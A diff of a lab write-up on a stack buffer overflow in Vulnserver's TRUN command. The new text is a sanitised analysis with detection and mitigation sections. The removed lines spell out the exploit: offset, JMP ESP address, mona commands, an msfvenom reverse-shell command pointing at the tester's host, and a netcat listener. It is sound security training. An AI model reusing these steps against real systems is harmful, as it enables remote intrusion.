@@ -1,188 +1,174 @@
 # TRUN to the Dark Side
 
-## Buffer Overflow Exploitation — Vulnserver (TRUN)
+## Stack-Based Buffer Overflow Analysis — Vulnserver (TRUN)
 
-**Type:** Stack-Based Buffer Overflow  
-**Target:** Vulnserver v1.00 — Windows 11 VM  
-**Attacker:** Parrot OS  
-**Tools:** Immunity Debugger, Mona.py, Metasploit Framework (msfvenom), Python3, Netcat
+**Status:** Complete  
+**Vulnerability:** Stack-based buffer overflow ([CWE-121](https://cwe.mitre.org/data/definitions/121.html))  
+**Target:** Vulnserver v1.00 on a Windows 11 VM  
+**Testing platform:** Parrot Security OS  
+**Tools:** Immunity Debugger, Mona.py, Metasploit Framework, Python 3, Netcat
 
----
+## Table of Contents
+
+- [Overview](#overview)
+- [Environment Setup](#environment-setup)
+- [1. Reconnaissance](#1-reconnaissance)
+- [2. Fuzzing](#2-fuzzing)
+- [3. Finding the Offset](#3-finding-the-offset)
+- [4. Controlling EIP](#4-controlling-eip)
+- [5. Identifying Bad Characters](#5-identifying-bad-characters)
+- [6. Control-Flow Analysis](#6-control-flow-analysis)
+- [7. Payload Analysis](#7-payload-analysis)
+- [8. Validating Impact](#8-validating-impact)
+- [Summary](#summary)
+- [Detection Opportunities](#detection-opportunities)
+- [Mitigation](#mitigation)
+- [Conclusion](#conclusion)
+- [References](#references)
 
 ## Overview
 
-This lab demonstrates a classic stack-based buffer overflow against Vulnserver, a deliberately vulnerable Windows TCP server. The goal is to gain a reverse shell on the target machine by overwriting the instruction pointer (EIP) and redirecting execution to custom shellcode.
+This lab investigates a classic stack-based buffer overflow in Vulnserver, a deliberately vulnerable Windows TCP server. The objective was to examine how an out-of-bounds write can corrupt a saved return address, demonstrate control of the 32-bit instruction pointer (EIP), and validate the security impact in a controlled virtual-machine environment.
 
----
+The research covers fuzzing, debugger-assisted crash analysis, memory corruption, control-flow manipulation, and the role of exploit mitigations. The scope is limited to the deliberately vulnerable application and the documented lab systems; results are specific to the tested configuration.
 
 ## Environment Setup
 
-| Role     | OS         | IP Address    |
-| -------- | ---------- | ------------- |
-| Attacker | Parrot OS  | 192.168.86.43 |
-| Target   | Windows 11 | 192.168.86.69 |
+| Role | Operating System | IP Address |
+|---|---|---|
+| Testing platform | Parrot Security OS | 192.168.86.43 |
+| Vulnerable target | Windows 11 | 192.168.86.69 |
 
-**Target software:**
+**Target software:** Vulnserver v1.00 (TCP port 9999), Immunity Debugger, Mona.py.
 
-- Vulnserver v1.00 (running on port 9999)
-- Immunity Debugger
-- Mona.py (placed in `C:\Program Files (x86)\Immunity Inc\Immunity Debugger\PyCommands\`)
+**Testing tools:** Python 3, Metasploit Framework, Netcat.
 
-**Attacker tools:**
-
-- Python3
-- Metasploit Framework (`msfvenom`, `msf-pattern_create`, `msf-pattern_offset`)
-- Netcat
-
----
+The use of EIP and 32-bit addresses reflects the architecture of the application under test, not necessarily the architecture of the Windows operating system.
 
 ## 1. Reconnaissance
 
-Connected to Vulnserver using Netcat to enumerate available commands:
+The server's command interface was inspected using Netcat. The `HELP` response listed the available commands, and `TRUN` was selected for investigation because it is a known vulnerable command in this training application.
 
-```bash
-nc 192.168.86.69 9999
-```
-
-![Vulnserver](screenshots/vulnserver-received-connection.png)
-
-Running `HELP` revealed the available commands. The `TRUN` command was identified as the target due to improper input validation making it vulnerable to a stack-based buffer overflow.
-
----
+![Vulnserver accepting a connection](screenshots/vulnserver-received-connection.png)
 
 ## 2. Fuzzing
 
-A Python fuzzer was written to send increasingly large buffers to the `TRUN` command until the server crashed.
+A Python fuzzer was used to submit progressively larger inputs to the vulnerable command while observing the process in Immunity Debugger.
 
-![Fuzzer](/scripts/fuzzer.py)
+**Observed result:** The server crashed at approximately 2,000 bytes. The debugger showed EIP containing `0x41414141` (four ASCII A characters), demonstrating that attacker-controlled input reached the instruction pointer.
 
-**Result:** Vulnserver crashed at approximately **2000 bytes**. Immunity Debugger confirmed EIP was overwritten with `41414141` (AAAA).
-
----
+The approximate crash threshold is distinct from the exact overwrite offset established in the next stage.
 
 ## 3. Finding the Offset
 
-A cyclic pattern of 2400 bytes was generated to find the exact EIP offset:
+A cyclic pattern was used to distinguish individual input positions and calculate where the saved return address was overwritten.
 
-```bash
-msf-pattern_create -l 2400
-```
+![EIP containing a cyclic pattern value](screenshots/eip.png)
 
-After sending the pattern and crashing the server, Immunity showed:
+![Exact overwrite offset reported by the pattern utility](screenshots/msf-exact-offset.png)
 
-![EIP](screenshots/eip.png)
-
-EIP: 386F4337
-
-```bash
-msf-pattern_offset -l 2400 -q 386f4337
-```
-
-![msf-offset](screenshots/msf-exact-offset.png)
-
-**Result:** Exact match at offset **2003 bytes**.
-
----
+**Observed result:** The exact EIP overwrite offset was 2,003 bytes in the tested configuration.
 
 ## 4. Controlling EIP
 
-A buffer of 2003 `A`s followed by `BBBB` was sent to verify EIP control:
+A controlled marker was used to verify the calculated offset independently of the initial crash.
 
-```python
-offset = 2003
-overflow = "A" * offset
-retn = "BBBB"
-```
+![Debugger showing the controlled EIP marker](screenshots/BBBB.png)
 
-![42BB](screenshots/BBBB.png)
+**Observed result:** EIP contained `0x42424242` (four ASCII B characters), confirming control of the saved return address. This established control-flow corruption, but by itself did not yet prove arbitrary code execution.
 
-**Result:** EIP = `42424242` (BBBB) — full control of the instruction pointer confirmed.
+## 5. Identifying Bad Characters
 
----
+The input-handling behavior was examined with Mona.py by comparing a test byte sequence against the bytes present in memory. The null byte was excluded from the test because it is a common string terminator.
 
-## 5. Finding Bad Characters
+![Mona byte-array analysis](screenshots/mona-bytearray.png)
 
-All bytes from `\x01` to `\xff` were sent after the offset to identify characters that would corrupt the shellcode. `\x00` was excluded as it is always a bad character for string-based overflows.
+![Debugger evidence of byte-sequence comparison](screenshots/mona-shellcode.png)
 
-```python
-!mona config -set workingfolder C:\mona
-!mona bytearray -b "\x00"
-!mona compare -f C:\mona\bytearray.bin -a 00BCF9CC
-```
+**Observed result:** Mona reported the tested sequence as unmodified. No additional problematic bytes were observed. This finding applies to the tested input path; null bytes are not universally prohibited in every buffer overflow.
 
-![mona](screenshots/mona-bytearray.png)
+## 6. Control-Flow Analysis
 
-![mona2](screenshots/mona-shellcode.png)
+Mona was used to inspect loaded modules for suitable control-flow instructions. The analysis identified a candidate in `essfunc.dll`, a library supplied with the vulnerable application.
 
-**Result:** Status — **Unmodified**. No additional bad characters found.
+![Mona module and pointer analysis](screenshots/mona-found-ptrs.png)
 
-**Bad characters: `\x00` only**
+**Observed result:** Nine candidate pointers were reported. A candidate in `essfunc.dll` was selected for the lab demonstration.
 
----
+The successful result is specific to the loaded modules and runtime protection settings of this process. A module's ASLR characteristics alone do not establish whether DEP is enabled for the entire process.
 
-## 6. Finding JMP ESP
+## 7. Payload Analysis
 
-Mona searched for all `JMP ESP` instructions excluding the bad character:
+The Metasploit Framework was used to prepare the demonstration payload for the tested 32-bit Windows process.
 
-![monaptrs](screenshots/mona-found-ptrs.png)
+![Payload generation output from the lab](screenshots/msfvenom.png)
 
-**Result:** 9 pointers found. Selected address from `essfunc.dll` (no ASLR/DEP): JMP ESP: 0x625011af
+**Observed result:** The original lab notes record a 351-byte encoded payload. The encoding was used for input compatibility, not as proof of endpoint detection evasion.
 
-Little-endian format for exploit: `\xaf\x11\x50\x62`
+## 8. Validating Impact
 
----
+The final controlled test resulted in a reverse shell from the vulnerable Windows application to the Parrot OS testing system.
 
-## 7. Generating Shellcode
+![Reverse shell received from the vulnerable lab application](screenshots/shell.png)
 
-```bash
-msfvenom -p windows/shell_reverse_tcp LHOST=192.168.86.43 LPORT=4444 EXITFUNC=thread -b "\x00" -f py
-```
-
-![msfvenom](screenshots/msfvenom.png)
-
-**Result:** 351-byte payload encoded with `x86/shikata_ga_nai`.
-
----
-
-## 8. Getting a Shell
-
-Final exploit structure:
-
-| Component | Size       | Value                        |
-| --------- | ---------- | ---------------------------- |
-| Padding   | 2003 bytes | `A` \* 2003                  |
-| EIP       | 4 bytes    | `\xaf\x11\x50\x62` (JMP ESP) |
-| NOP sled  | 16 bytes   | `\x90` \* 16                 |
-| Shellcode | 351 bytes  | msfvenom reverse shell       |
-
-Setup a listener on Parrot:
-
-```bash
-nc -lvnp 4444
-```
-
-Exploit `final-exploit.py` executed — reverse shell received on attacker machine, and we got a shell.
-
-![Shell](screenshots/shell.png)
-
----
+**Observed result:** Remote code execution was demonstrated in the tested process context. The available documentation does not establish administrator or SYSTEM privileges, so no privilege escalation is claimed.
 
 ## Summary
 
-| Step               | Result                     |
-| ------------------ | -------------------------- |
-| Vulnerable command | TRUN                       |
-| Crash size         | ~2000 bytes                |
-| Exact offset       | 2003 bytes                 |
-| Bad characters     | `\x00` only                |
-| JMP ESP address    | `0x625011af` (essfunc.dll) |
-| Shellcode size     | 351 bytes                  |
-| Result             | Reverse shell on target    |
+| Finding | Observed Result |
+|---|---|
+| Vulnerability class | Stack-based buffer overflow (CWE-121) |
+| Affected command | `TRUN` |
+| Approximate crash size | 2,000 bytes |
+| Exact EIP overwrite offset | 2,003 bytes |
+| Instruction pointer control | Confirmed with a controlled marker |
+| Byte-sequence comparison | No additional bad characters observed |
+| Control-flow candidate | `essfunc.dll` |
+| Final impact | Reverse shell in the tested lab process context |
 
----
+The results demonstrate a progression from an availability failure to controlled memory corruption and ultimately code execution in a deliberately vulnerable application.
+
+## Detection Opportunities
+
+The following are proposed detection opportunities, not detections validated during this lab:
+
+- Unexpected application crashes or repeated access violations in network-facing processes.
+- Unusually large or malformed requests to the affected service.
+- Windows Error Reporting and application crash telemetry indicating memory corruption.
+- Unexpected process creation or outbound connections associated with a network-facing application.
+- Endpoint exploit-protection alerts where the relevant mitigations and monitoring are enabled.
+
+Correlating network activity, application crashes, process telemetry, and outbound connections provides greater context than any individual signal alone.
 
 ## Mitigation
 
-Real-world applications should validate and sanitize all input, enforce strict buffer size limits, and be compiled with modern protections such as ASLR, DEP/NX, and stack canaries. Vulnserver intentionally omits these protections for educational purposes.
+### Correct the underlying vulnerability
 
----
+- Enforce destination-buffer capacity before copying untrusted input, accounting for terminators where required.
+- Reject malformed or oversized requests before processing them.
+- Prefer memory-safe languages or bounded, carefully reviewed memory operations where practical.
+- Add regression tests, fuzz testing, and memory-safety instrumentation during development.
+
+### Reduce exploitability and impact
+
+- Enable compiler stack protection, such as Microsoft's `/GS` option.
+- Enable address space layout randomization (ASLR) and data execution prevention (DEP/NX) where compatible.
+- Apply appropriate Windows exploit-protection settings and validate application compatibility.
+- Run network-facing services with least privilege, restrict unnecessary network exposure, and monitor unexpected outbound connections.
+
+These protections reduce exploitability and potential impact, but do not repair the underlying out-of-bounds write.
+
+## Conclusion
+
+This lab demonstrated the security impact of unsafe memory handling in a deliberately vulnerable network service. Debugger evidence established the difference between a process crash, control of the instruction pointer, and actual code execution.
+
+The exercise strengthened practical understanding of stack memory, 32-bit control flow, fuzz testing, debugger-assisted analysis, and the defensive importance of memory-safe implementation and runtime exploit mitigations.
+
+The results are specific to the lab configuration and do not establish that the same behavior would occur in a hardened application or a differently configured Windows environment.
+
+## References
+
+- [MITRE CWE-121: Stack-based Buffer Overflow](https://cwe.mitre.org/data/definitions/121.html)
+- [Microsoft: Exploit protection reference](https://learn.microsoft.com/defender-endpoint/exploit-protection-reference)
+- [Microsoft: Apply mitigations to help prevent attacks through vulnerabilities](https://learn.microsoft.com/defender-endpoint/exploit-protection)
+
